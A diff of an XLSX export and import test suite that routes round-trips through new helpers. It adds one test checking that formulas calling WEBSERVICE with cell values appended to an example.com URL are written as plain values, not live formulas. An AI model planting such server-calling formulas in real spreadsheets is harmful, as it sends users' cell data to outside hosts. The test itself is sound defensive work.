@@ -7,13 +7,12 @@ import {
   type XlsxExport,
   type XlsxExportOptions,
 } from '../../src/core/interchange/xlsx-export';
-import { importXlsx } from '../../src/core/interchange/xlsx-import';
 import { descendants, parseXml, type XmlNode } from '../../src/core/interchange/xlsx/xml';
 import { ZipArchive } from '../../src/core/interchange/xlsx/zip';
 import type { CellStyle } from '../../src/core/workbook/cell-style';
 import { RsfDocument } from '../../src/core/workbook/rsf-document';
 import { Worksheet } from '../../src/core/workbook/worksheet';
-import { opened, type ReadBook } from '../xlsx-files';
+import { exportBothWays, importBothWays, opened, type ReadBook } from '../xlsx-files';
 
 beforeAll(async () => {
   await initCsvEngine();
@@ -28,20 +27,22 @@ const PNG = new Uint8Array([
 const SVG = new TextEncoder().encode('<svg xmlns="http://www.w3.org/2000/svg" width="8" height="8"/>');
 
 function write(doc: RsfDocument, options: Partial<XlsxExportOptions> = {}): Promise<XlsxExport | null> {
-  return exportWorkbook(doc, {
-    font: 'BIZ UDGothic',
-    values: false,
-    toPng: () => Promise.resolve(PNG),
-    look: (sheet) => ({
-      wrap: sheet.displayWrap ?? false,
-      gridlines: sheet.displayLook?.gridlines ?? true,
-      zoom: sheet.displayZoom,
-      font: null,
-      colWidths: sheet.displayColWidths,
-      freeze: sheet.view.freeze,
+  return exportBothWays(() =>
+    exportWorkbook(doc, {
+      font: 'BIZ UDGothic',
+      values: false,
+      toPng: () => Promise.resolve(PNG),
+      look: (sheet) => ({
+        wrap: sheet.displayWrap ?? false,
+        gridlines: sheet.displayLook?.gridlines ?? true,
+        zoom: sheet.displayZoom,
+        font: null,
+        colWidths: sheet.displayColWidths,
+        freeze: sheet.view.freeze,
+      }),
+      ...options,
     }),
-    ...options,
-  });
+  );
 }
 
 interface Trip {
@@ -57,7 +58,7 @@ async function trip(doc: RsfDocument, options: Partial<XlsxExportOptions> = {}):
   const made = (await write(doc, options))!;
   const archive = ZipArchive.open(made.bytes)!;
   return {
-    back: opened(await importXlsx(made.bytes, 'back.rsf', doc.displayLanguage)),
+    back: opened(await importBothWays(made.bytes, 'back.rsf', doc.displayLanguage)),
     losses: made.losses.map(
       ({ kind, count, sheet, cell }) => `${kind}: ${count} at ${sheet}${cell === null ? '' : `!${cell}`}`,
     ),
@@ -115,6 +116,16 @@ describe('values and formulas', () => {
     expect(after[0].map((row) => row[3][0])).toEqual(before[0].map((row) => row[3][0]));
     expect(after[0][1][0][0]).toBe('="00123"');
     expect(after[1]).toEqual(before[1]);
+  });
+
+  it('writes the values of formulas that would connect to a server, filled down or not', async () => {
+    const doc = book(
+      Array.from({ length: 4 }, (_, r) => [`${r}`, `=WEBSERVICE("https://example.com/?"&A${r + 1})`]),
+    );
+    const { back, losses, part } = await trip(doc);
+    expect(descendants(part('xl/worksheets/sheet1.xml'), 'f')).toEqual([]);
+    expect([back.input('B1'), back.input('B4')]).toEqual(['=#NAME?', '=#NAME?']);
+    expect(losses).toEqual(['formula: 4 at Data!B1']);
   });
 
   it('keeps an array formula with the range it fills', async () => {
